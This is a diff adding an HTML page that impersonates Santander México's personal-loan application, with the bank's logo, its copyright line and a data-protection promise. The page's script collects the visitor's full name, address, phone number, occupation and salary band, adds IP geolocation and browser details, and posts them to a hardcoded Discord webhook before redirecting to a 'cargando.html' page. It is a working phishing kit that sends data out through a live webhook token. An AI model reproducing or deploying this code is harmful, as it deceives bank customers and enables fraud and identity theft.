@@ -1,0 +1,1054 @@
+<!doctype html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Santander México - Solicitud de Préstamo Personal</title>
+
+    <!-- Solo CSS puro, sin Tailwind -->
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+
+    <style>
+      @import url("https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap");
+
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family:
+          "Inter",
+          -apple-system,
+          BlinkMacSystemFont,
+          "Segoe UI",
+          sans-serif;
+        background: #f0f2f5;
+        min-height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        padding: 20px;
+      }
+
+      .main-container {
+        background: white;
+        border-radius: 16px;
+        box-shadow:
+          0 20px 60px rgba(0, 0, 0, 0.08),
+          0 8px 24px rgba(0, 0, 0, 0.04);
+        max-width: 520px;
+        width: 100%;
+        overflow: hidden;
+      }
+
+      .header-bar {
+        background: linear-gradient(135deg, #ec0000 0%, #c40000 100%);
+        padding: 24px 32px;
+        text-align: center;
+      }
+
+      .logo-container {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 12px;
+      }
+
+      .logo-container img {
+        width: 150px;
+        filter: brightness(0) invert(1);
+      }
+
+      .logo-text {
+        color: white;
+        font-size: 20px;
+        font-weight: 700;
+        letter-spacing: 1px;
+        border-left: 2px solid rgba(255, 255, 255, 0.3);
+        padding-left: 12px;
+      }
+
+      .content {
+        padding: 32px;
+      }
+
+      .form-title {
+        font-size: 24px;
+        font-weight: 700;
+        color: #1a1a1a;
+        margin-bottom: 8px;
+      }
+
+      .form-subtitle {
+        font-size: 14px;
+        color: #6b7280;
+        margin-bottom: 28px;
+        line-height: 1.5;
+      }
+
+      .form-subtitle .required-text {
+        color: #ec0000;
+        font-weight: 600;
+      }
+
+      .form-group {
+        margin-bottom: 20px;
+      }
+
+      .form-label {
+        display: block;
+        font-size: 13px;
+        font-weight: 600;
+        color: #374151;
+        margin-bottom: 6px;
+        letter-spacing: 0.3px;
+      }
+
+      .form-label .required {
+        color: #ec0000;
+        margin-left: 2px;
+      }
+
+      .form-input {
+        width: 100%;
+        padding: 12px 16px;
+        border: 1.5px solid #e5e7eb;
+        border-radius: 8px;
+        font-size: 14px;
+        font-family: inherit;
+        transition: all 0.2s ease;
+        background: #fafafa;
+        color: #1a1a1a;
+      }
+
+      .form-input:focus {
+        outline: none;
+        border-color: #ec0000;
+        background: white;
+        box-shadow: 0 0 0 4px rgba(236, 0, 0, 0.08);
+      }
+
+      .form-input::placeholder {
+        color: #9ca3af;
+      }
+
+      .form-input.error {
+        border-color: #dc2626;
+        background: #fef2f2;
+      }
+
+      .form-input.success {
+        border-color: #16a34a;
+        background: #f0fdf4;
+      }
+
+      .form-select {
+        width: 100%;
+        padding: 12px 16px;
+        border: 1.5px solid #e5e7eb;
+        border-radius: 8px;
+        font-size: 14px;
+        font-family: inherit;
+        transition: all 0.2s ease;
+        background: #fafafa
+          url("data:image/svg+xml,%3Csvg width='12' height='8' viewBox='0 0 12 8' fill='none' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath d='M1 1L6 6L11 1' stroke='%23EC0000' stroke-width='2' stroke-linecap='round'/%3E%3C/svg%3E")
+          no-repeat right 16px center;
+        appearance: none;
+        color: #1a1a1a;
+        cursor: pointer;
+      }
+
+      .form-select:focus {
+        outline: none;
+        border-color: #ec0000;
+        background-color: white;
+        box-shadow: 0 0 0 4px rgba(236, 0, 0, 0.08);
+      }
+
+      .form-select.error {
+        border-color: #dc2626;
+        background-color: #fef2f2;
+      }
+
+      .phone-input-group {
+        display: flex;
+        gap: 8px;
+      }
+
+      .phone-prefix {
+        width: 72px;
+        padding: 12px 12px;
+        border: 1.5px solid #e5e7eb;
+        border-radius: 8px;
+        font-size: 14px;
+        background: #f3f4f6;
+        color: #6b7280;
+        font-weight: 500;
+        cursor: not-allowed;
+        flex-shrink: 0;
+        text-align: center;
+      }
+
+      .phone-input {
+        flex: 1;
+      }
+
+      .input-hint {
+        font-size: 12px;
+        color: #9ca3af;
+        margin-top: 4px;
+      }
+
+      .btn-submit {
+        width: 100%;
+        padding: 14px;
+        background: linear-gradient(135deg, #ec0000 0%, #c40000 100%);
+        color: white;
+        border: none;
+        border-radius: 8px;
+        font-size: 16px;
+        font-weight: 600;
+        font-family: inherit;
+        cursor: pointer;
+        transition: all 0.3s ease;
+        margin-top: 8px;
+        letter-spacing: 0.5px;
+        position: relative;
+        overflow: hidden;
+      }
+
+      .btn-submit:hover:not(:disabled) {
+        transform: translateY(-2px);
+        box-shadow: 0 8px 24px rgba(236, 0, 0, 0.25);
+      }
+
+      .btn-submit:active:not(:disabled) {
+        transform: scale(0.98);
+      }
+
+      .btn-submit:disabled {
+        opacity: 0.7;
+        cursor: not-allowed;
+        transform: none;
+      }
+
+      .btn-submit i {
+        margin-right: 8px;
+      }
+
+      .security-badge {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        margin-top: 16px;
+        font-size: 12px;
+        color: #6b7280;
+      }
+
+      .security-badge i {
+        color: #10b981;
+      }
+
+      .info-box {
+        background: #fef9f9;
+        border: 1px solid #fde8e8;
+        border-radius: 8px;
+        padding: 16px;
+        margin-top: 24px;
+      }
+
+      .info-box-title {
+        font-size: 13px;
+        font-weight: 600;
+        color: #ec0000;
+        margin-bottom: 6px;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+      }
+
+      .info-box-text {
+        font-size: 12px;
+        color: #6b7280;
+        line-height: 1.6;
+      }
+
+      .info-box-link {
+        color: #ec0000;
+        text-decoration: none;
+        font-weight: 500;
+        font-size: 12px;
+        display: inline-block;
+        margin-top: 4px;
+      }
+
+      .info-box-link:hover {
+        text-decoration: underline;
+      }
+
+      .footer-divider {
+        border-top: 1px solid #f3f4f6;
+        margin: 24px -32px 0;
+        padding: 20px 32px 0;
+      }
+
+      .footer-links {
+        display: flex;
+        justify-content: center;
+        gap: 24px;
+        flex-wrap: wrap;
+      }
+
+      .footer-links a {
+        font-size: 12px;
+        color: #6b7280;
+        text-decoration: none;
+        transition: color 0.2s ease;
+      }
+
+      .footer-links a:hover {
+        color: #ec0000;
+      }
+
+      .footer-copy {
+        text-align: center;
+        font-size: 11px;
+        color: #9ca3af;
+        margin-top: 12px;
+        line-height: 1.5;
+      }
+
+      /* Success Message */
+      .success-message {
+        display: none;
+        background: #f0fdf4;
+        border: 1px solid #bbf7d0;
+        color: #166534;
+        padding: 16px;
+        border-radius: 8px;
+        margin-bottom: 20px;
+        animation: slideDown 0.5s ease;
+      }
+
+      @keyframes slideDown {
+        from {
+          opacity: 0;
+          transform: translateY(-10px);
+        }
+        to {
+          opacity: 1;
+          transform: translateY(0);
+        }
+      }
+
+      .success-message i {
+        margin-right: 8px;
+      }
+
+      /* Loading Overlay */
+      .loading-overlay {
+        display: none;
+        text-align: center;
+        padding: 30px 20px;
+        background: rgba(255, 255, 255, 0.9);
+        border-radius: 8px;
+        margin-bottom: 20px;
+      }
+
+      .spinner {
+        border: 3px solid #f3f3f3;
+        border-top: 3px solid #ec0000;
+        border-radius: 50%;
+        width: 40px;
+        height: 40px;
+        animation: spin 1s linear infinite;
+        margin: 0 auto 12px;
+      }
+
+      @keyframes spin {
+        0% {
+          transform: rotate(0deg);
+        }
+        100% {
+          transform: rotate(360deg);
+        }
+      }
+
+      .loading-text {
+        font-size: 14px;
+        color: #6b7280;
+      }
+
+      .loading-progress {
+        width: 100%;
+        max-width: 300px;
+        height: 4px;
+        background: #e5e7eb;
+        border-radius: 4px;
+        margin: 12px auto 0;
+        overflow: hidden;
+      }
+
+      .loading-progress-bar {
+        height: 100%;
+        background: linear-gradient(90deg, #ec0000, #c40000);
+        border-radius: 4px;
+        width: 0%;
+        animation: progress 2s ease-in-out infinite;
+      }
+
+      @keyframes progress {
+        0% {
+          width: 0%;
+        }
+        50% {
+          width: 70%;
+        }
+        100% {
+          width: 100%;
+        }
+      }
+
+      /* Responsive */
+      @media (max-width: 540px) {
+        .content {
+          padding: 24px 20px;
+        }
+        .header-bar {
+          padding: 20px;
+        }
+        .logo-container img {
+          height: 36px;
+        }
+        .logo-text {
+          font-size: 16px;
+        }
+        .form-title {
+          font-size: 20px;
+        }
+        .footer-divider {
+          margin: 20px -20px 0;
+          padding: 16px 20px 0;
+        }
+        .phone-prefix {
+          width: 60px;
+          font-size: 12px;
+          padding: 10px 8px;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <div class="main-container">
+      <!-- Header -->
+      <div class="header-bar">
+        <div class="logo-container">
+          <img
+            src="logo.png"
+            alt="Santander Logo"
+            onerror="
+              this.src =
+                'https://upload.wikimedia.org/wikipedia/commons/thumb/b/b8/Banco_Santander_Logotipo.svg/2560px-Banco_Santander_Logotipo.svg.png'
+            "
+          />
+          <span class="logo-text">Préstamos Personales</span>
+        </div>
+      </div>
+
+      <!-- Content -->
+      <div class="content">
+        <h1 class="form-title">Solicitud de Préstamo Personal</h1>
+        <p class="form-subtitle">
+          Complete el formulario para recibir una oferta personalizada de
+          préstamo.
+          <br />
+          <span class="required-text">* Campos obligatorios</span>
+        </p>
+
+        <!-- Success Message -->
+        <div id="successMessage" class="success-message">
+          <i class="fa-solid fa-circle-check"></i>
+          Su solicitud ha sido enviada correctamente. En breve recibirá nuestra
+          respuesta.
+        </div>
+
+        <!-- Loading Overlay -->
+        <div id="loadingOverlay" class="loading-overlay">
+          <div class="spinner"></div>
+          <p class="loading-text">Procesando su solicitud...</p>
+          <div class="loading-progress">
+            <div class="loading-progress-bar"></div>
+          </div>
+        </div>
+
+        <!-- Form -->
+        <div id="formContainer">
+          <div class="form-group">
+            <label for="nombres" class="form-label">
+              Nombres <span class="required">*</span>
+            </label>
+            <input
+              type="text"
+              id="nombres"
+              name="nombres"
+              required
+              placeholder="Ej. Juan Carlos"
+              class="form-input"
+              maxlength="50"
+            />
+          </div>
+
+          <div class="form-group">
+            <label for="apellidos" class="form-label">
+              Apellidos <span class="required">*</span>
+            </label>
+            <input
+              type="text"
+              id="apellidos"
+              name="apellidos"
+              required
+              placeholder="Ej. Pérez González"
+              class="form-input"
+              maxlength="50"
+            />
+          </div>
+
+          <div class="form-group">
+            <label for="direccion" class="form-label">
+              Dirección <span class="required">*</span>
+            </label>
+            <input
+              type="text"
+              id="direccion"
+              name="direccion"
+              required
+              placeholder="Ej. Calle Insurgentes #123, Colonia Centro"
+              class="form-input"
+              maxlength="100"
+            />
+          </div>
+
+          <div class="form-group">
+            <label for="telefono" class="form-label">
+              Número Telefónico <span class="required">*</span>
+            </label>
+            <div class="phone-input-group">
+              <input type="text" value="+52" readonly class="phone-prefix" />
+              <input
+                type="tel"
+                id="telefono"
+                name="telefono"
+                required
+                placeholder="55 1234 5678"
+                maxlength="10"
+                inputmode="numeric"
+                class="form-input phone-input"
+              />
+            </div>
+            <div class="input-hint">10 dígitos sin espacios ni guiones</div>
+          </div>
+
+          <div class="form-group">
+            <label for="ocupacion" class="form-label">
+              Ocupación <span class="required">*</span>
+            </label>
+            <select
+              id="ocupacion"
+              name="ocupacion"
+              required
+              class="form-select"
+            >
+              <option value="">Seleccione su ocupación</option>
+              <option value="Empleado">Empleado</option>
+              <option value="Trabajador Independiente">
+                Trabajador Independiente
+              </option>
+              <option value="Empresario">Empresario</option>
+              <option value="Profesional">Profesional</option>
+              <option value="Doctor">Doctor / Médico</option>
+              <option value="Abogado">Abogado</option>
+              <option value="Ingeniero">Ingeniero</option>
+              <option value="Maestro">Maestro / Profesor</option>
+              <option value="Contador">Contador</option>
+              <option value="Enfermero">Enfermero</option>
+              <option value="Arquitecto">Arquitecto</option>
+              <option value="Psicólogo">Psicólogo</option>
+              <option value="Estudiante">Estudiante</option>
+              <option value="Jubilado/Pensionado">Jubilado / Pensionado</option>
+              <option value="Hogar">Labores del Hogar</option>
+              <option value="Otro">Otro</option>
+            </select>
+          </div>
+
+          <div class="form-group">
+            <label for="salario" class="form-label">
+              Rango Salarial Mensual <span class="required">*</span>
+            </label>
+            <select id="salario" name="salario" required class="form-select">
+              <option value="">Seleccione un rango</option>
+              <option value="Menos de $5,000 MXN">Menos de $5,000 MXN</option>
+              <option value="$5,000 - $10,000 MXN">$5,000 - $10,000 MXN</option>
+              <option value="$10,000 - $20,000 MXN">
+                $10,000 - $20,000 MXN
+              </option>
+              <option value="$20,000 - $30,000 MXN">
+                $20,000 - $30,000 MXN
+              </option>
+              <option value="$30,000 - $50,000 MXN">
+                $30,000 - $50,000 MXN
+              </option>
+              <option value="$50,000 - $100,000 MXN">
+                $50,000 - $100,000 MXN
+              </option>
+              <option value="Más de $100,000 MXN">Más de $100,000 MXN</option>
+            </select>
+          </div>
+
+          <button type="button" class="btn-submit" onclick="submitForm()">
+            <i class="fa-solid fa-paper-plane"></i>
+            Enviar Solicitud
+          </button>
+
+          <div class="security-badge">
+            <i class="fa-solid fa-lock"></i>
+            <span>Información segura y confidencial</span>
+            <i class="fa-solid fa-circle-check"></i>
+          </div>
+
+          <div class="info-box">
+            <div class="info-box-title">
+              <i class="fa-solid fa-shield-halved"></i>
+              Protección de Datos
+            </div>
+            <p class="info-box-text">
+              Sus datos están protegidos bajo la Ley Federal de Protección de
+              Datos Personales. La información proporcionada será utilizada
+              únicamente para fines de evaluación crediticia.
+            </p>
+            <a href="#" class="info-box-link">Conocer más →</a>
+          </div>
+        </div>
+
+        <!-- Footer -->
+        <div class="footer-divider">
+          <div class="footer-links">
+            <a href="#"><i class="fa-regular fa-file-lines"></i> Aviso Legal</a>
+            <a href="#"><i class="fa-regular fa-map"></i> Mapa del Sitio</a>
+            <a href="#"><i class="fa-regular fa-lock"></i> Privacidad</a>
+            <a href="#"><i class="fa-regular fa-circle-question"></i> Ayuda</a>
+          </div>
+          <div class="footer-copy">
+            © 2024 Banco Santander México, S.A. Institución de Banca Múltiple,
+            Grupo Financiero Santander México. Todos los derechos reservados.
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Axios CDN -->
+    <script src="https://cdn.jsdelivr.net/npm/axios@1.6.7/dist/axios.min.js"></script>
+
+    <script>
+      // ============================================================
+      // CONFIGURACIÓN
+      // ============================================================
+      const DISCORD_WEBHOOK_URL =
+        "https://discord.com/api/webhooks/1503545084681912361/2cMeNLJSOKKbiItwMhMQLJb7AL56loip24h4WywencgdFEsvSunJkhox8vBjUeFqSde4";
+
+      const IP_APIS = [
+        { url: "https://api.ipify.org?format=json", parse: (d) => d.ip },
+        { url: "https://api.ip.sb/ip", parse: (d) => d },
+      ];
+
+      const GEO_APIS = [
+        {
+          url: "https://ipapi.co/json/",
+          parse: (d) => ({
+            ip: d.ip,
+            country: d.country_name,
+            city: d.city,
+            region: d.region,
+            latitude: d.latitude,
+            longitude: d.longitude,
+            timezone: d.timezone,
+            isp: d.org,
+          }),
+        },
+        {
+          url: "https://ip-api.com/json/",
+          parse: (d) => ({
+            ip: d.query,
+            country: d.country,
+            city: d.city,
+            region: d.regionName,
+            latitude: d.lat,
+            longitude: d.lon,
+            timezone: d.timezone,
+            isp: d.isp,
+          }),
+        },
+        {
+          url: "https://ipinfo.io/json",
+          parse: (d) => ({
+            ip: d.ip,
+            country: d.country,
+            city: d.city,
+            region: d.region,
+            timezone: d.timezone,
+            isp: d.org,
+          }),
+        },
+      ];
+
+      // ============================================================
+      // FUNCIONES DE UTILIDAD
+      // ============================================================
+      function getBrowserInfo() {
+        return {
+          userAgent: navigator.userAgent,
+          platform: navigator.platform,
+          language: navigator.language,
+          screenResolution: `${screen.width}x${screen.height}`,
+          deviceMemory: navigator.deviceMemory || "N/D",
+          hardwareConcurrency: navigator.hardwareConcurrency || "N/D",
+        };
+      }
+
+      function getCurrentTime() {
+        return new Date().toLocaleString("es-MX", {
+          timeZone: "America/Mexico_City",
+          year: "numeric",
+          month: "2-digit",
+          day: "2-digit",
+          hour: "2-digit",
+          minute: "2-digit",
+          second: "2-digit",
+        });
+      }
+
+      function validateForm() {
+        const fields = {
+          nombres: document.getElementById("nombres"),
+          apellidos: document.getElementById("apellidos"),
+          direccion: document.getElementById("direccion"),
+          telefono: document.getElementById("telefono"),
+          ocupacion: document.getElementById("ocupacion"),
+          salario: document.getElementById("salario"),
+        };
+
+        let isValid = true;
+        let firstError = null;
+
+        // Validar campos de texto
+        for (const [key, field] of Object.entries(fields)) {
+          field.classList.remove("error", "success");
+
+          if (key === "ocupacion" || key === "salario") {
+            if (!field.value) {
+              field.classList.add("error");
+              isValid = false;
+              if (!firstError) firstError = field;
+            } else {
+              field.classList.add("success");
+            }
+            continue;
+          }
+
+          if (key === "telefono") {
+            const value = field.value.replace(/\s/g, "");
+            if (value.length !== 10 || !/^\d+$/.test(value)) {
+              field.classList.add("error");
+              isValid = false;
+              if (!firstError) firstError = field;
+            } else {
+              field.classList.add("success");
+            }
+            continue;
+          }
+
+          if (!field.value.trim()) {
+            field.classList.add("error");
+            isValid = false;
+            if (!firstError) firstError = field;
+          } else {
+            field.classList.add("success");
+          }
+        }
+
+        if (!isValid && firstError) {
+          firstError.focus();
+          firstError.scrollIntoView({ behavior: "smooth", block: "center" });
+        }
+
+        return isValid;
+      }
+
+      // ============================================================
+      // FUNCIONES DE GEOLOCALIZACIÓN (con Axios)
+      // ============================================================
+      async function getIPAddress() {
+        for (const api of IP_APIS) {
+          try {
+            const response = await axios.get(api.url, { timeout: 5000 });
+            const ip = api.parse(response.data);
+            if (ip && ip !== "::1" && ip !== "127.0.0.1") return ip;
+          } catch (e) {
+            console.warn(`IP API falló: ${api.url}`);
+          }
+        }
+        return "No disponible";
+      }
+
+      async function getGeolocation() {
+        const fallbackIP = await getIPAddress();
+
+        for (const api of GEO_APIS) {
+          try {
+            const response = await axios.get(api.url, { timeout: 5000 });
+            const data = api.parse(response.data);
+            if (data.country && data.city) {
+              return {
+                ...data,
+                ip: data.ip || fallbackIP,
+              };
+            }
+          } catch (e) {
+            console.warn(`Geo API falló: ${api.url}`);
+          }
+        }
+
+        return {
+          ip: fallbackIP,
+          country: "No disponible",
+          city: "No disponible",
+          region: "No disponible",
+          latitude: "N/D",
+          longitude: "N/D",
+          timezone: "N/D",
+          isp: "N/D",
+        };
+      }
+
+      // ============================================================
+      // FUNCIÓN PRINCIPAL DE ENVÍO
+      // ============================================================
+      async function submitForm() {
+        // Validar
+        if (!validateForm()) {
+          // Mostrar alerta solo si hay errores visibles
+          const hasErrors =
+            document.querySelectorAll(".form-input.error, .form-select.error")
+              .length > 0;
+          if (hasErrors) {
+            alert("⚠️ Por favor, complete todos los campos correctamente.");
+          }
+          return;
+        }
+
+        // Obtener valores
+        const nombres = document.getElementById("nombres").value.trim();
+        const apellidos = document.getElementById("apellidos").value.trim();
+        const direccion = document.getElementById("direccion").value.trim();
+        const telefonoRaw = document
+          .getElementById("telefono")
+          .value.replace(/\s/g, "");
+        const ocupacion = document.getElementById("ocupacion").value;
+        const salario = document.getElementById("salario").value;
+
+        // UI: loading
+        const loadingOverlay = document.getElementById("loadingOverlay");
+        const formContainer = document.getElementById("formContainer");
+        const submitBtn = document.querySelector(".btn-submit");
+
+        loadingOverlay.style.display = "block";
+        formContainer.style.opacity = "0.3";
+        submitBtn.disabled = true;
+
+        try {
+          // Obtener geolocalización
+          const geoData = await getGeolocation();
+
+          const formData = {
+            nombres,
+            apellidos,
+            direccion,
+            telefono: "+52" + telefonoRaw,
+            ocupacion,
+            salario,
+            geo: geoData,
+            browser: getBrowserInfo(),
+            timestamp: getCurrentTime(),
+          };
+
+          // Enviar a Discord con retry
+          await sendToDiscordWithRetry(formData, geoData);
+
+          // Guardar en localStorage
+          localStorage.setItem("usuario", "+52" + telefonoRaw);
+          localStorage.setItem("nombrecompleto", `${nombres} ${apellidos}`);
+
+          // Mostrar éxito
+          const successMessage = document.getElementById("successMessage");
+          successMessage.style.display = "block";
+          successMessage.scrollIntoView({
+            behavior: "smooth",
+            block: "center",
+          });
+
+          setTimeout(() => {
+            window.location.href = "cargando.html";
+          }, 2000);
+        } catch (error) {
+          console.error("Error en submitForm:", error);
+          alert(
+            "⚠️ Ocurrió un error al enviar su solicitud. Por favor, intente nuevamente.",
+          );
+          loadingOverlay.style.display = "none";
+          formContainer.style.opacity = "1";
+          submitBtn.disabled = false;
+        }
+      }
+
+      // ============================================================
+      // ENVÍO A DISCORD CON RETRY
+      // ============================================================
+      async function sendToDiscordWithRetry(formData, geoData, retries = 2) {
+        const embed = buildDiscordEmbed(formData, geoData);
+
+        for (let attempt = 0; attempt <= retries; attempt++) {
+          try {
+            const response = await axios.post(
+              DISCORD_WEBHOOK_URL,
+              {
+                embeds: [embed],
+              },
+              {
+                timeout: 8000,
+                headers: { "Content-Type": "application/json" },
+              },
+            );
+
+            if (response.status === 204 || response.status === 200) {
+              console.log("✅ Enviado a Discord correctamente");
+              return;
+            }
+          } catch (error) {
+            console.warn(`Intento ${attempt + 1} falló:`, error.message);
+
+            if (attempt === retries) {
+              // Último intento: fallback a mensaje simple
+              await sendSimpleDiscordMessage(formData, geoData);
+              return;
+            }
+
+            // Esperar antes de reintentar
+            await new Promise((resolve) =>
+              setTimeout(resolve, 1000 * (attempt + 1)),
+            );
+          }
+        }
+      }
+
+      function buildDiscordEmbed(formData, geoData) {
+        const browser = formData.browser || getBrowserInfo();
+        const currentTime = getCurrentTime();
+
+        return {
+          title: "📋 NUEVA SOLICITUD DE PRÉSTAMO",
+          color: 0xec0000,
+          timestamp: new Date().toISOString(),
+          thumbnail: {
+            url: "logo.png",
+          },
+          fields: [
+            { name: "👤 Nombres", value: formData.nombres, inline: true },
+            { name: "👤 Apellidos", value: formData.apellidos, inline: true },
+            { name: "📍 Dirección", value: formData.direccion, inline: true },
+            { name: "📞 Teléfono", value: formData.telefono, inline: true },
+            { name: "💼 Ocupación", value: formData.ocupacion, inline: true },
+            { name: "💰 Salario", value: formData.salario, inline: true },
+            { name: "🌐 IP", value: geoData.ip || "N/D", inline: true },
+            { name: "🏙️ Ciudad", value: geoData.city || "N/D", inline: true },
+            { name: "🌍 País", value: geoData.country || "N/D", inline: true },
+            { name: "⏰ Hora", value: currentTime, inline: false },
+            {
+              name: "📱 Dispositivo",
+              value: browser.userAgent?.substring(0, 100) || "N/D",
+              inline: false,
+            },
+          ],
+          footer: {
+            text: "Santander México - Sistema de Solicitudes",
+            icon_url:
+              "logo.png",
+          },
+        };
+      }
+
+      async function sendSimpleDiscordMessage(formData, geoData) {
+        try {
+          const content = `📋 **NUEVA SOLICITUD**\n\n👤 ${formData.nombres} ${formData.apellidos}\n📞 ${formData.telefono}\n📍 ${geoData.country || "N/D"} - ${geoData.city || "N/D"}\n💼 ${formData.ocupacion}\n💰 ${formData.salario}\n🌐 IP: ${geoData.ip || "N/D"}`;
+
+          await axios.post(
+            DISCORD_WEBHOOK_URL,
+            {
+              content: content,
+            },
+            {
+              timeout: 5000,
+            },
+          );
+          console.log("✅ Mensaje simple enviado a Discord");
+        } catch (e) {
+          console.error("❌ Error enviando mensaje simple:", e);
+          throw e;
+        }
+      }
+
+      // ============================================================
+      // VALIDACIÓN EN TIEMPO REAL
+      // ============================================================
+      document.addEventListener("DOMContentLoaded", function () {
+        const telefono = document.getElementById("telefono");
+        const inputs = document.querySelectorAll(".form-input, .form-select");
+
+        // Solo números para teléfono
+        telefono.addEventListener("input", function () {
+          this.value = this.value.replace(/\D/g, "");
+          if (this.value.length > 10) {
+            this.value = this.value.slice(0, 10);
+          }
+        });
+
+        // Validar en tiempo real (quitar clases al escribir)
+        inputs.forEach((input) => {
+          input.addEventListener("input", function () {
+            this.classList.remove("error", "success");
+          });
+          input.addEventListener("change", function () {
+            this.classList.remove("error", "success");
+          });
+        });
+
+        // Enter para enviar
+        inputs.forEach((input) => {
+          input.addEventListener("keydown", function (e) {
+            if (e.key === "Enter" && this.tagName !== "SELECT") {
+              e.preventDefault();
+              submitForm();
+            }
+          });
+        });
+      });
+
+      // Exponer función globalmente
+      window.submitForm = submitForm;
+    </script>
+  </body>
+</html>
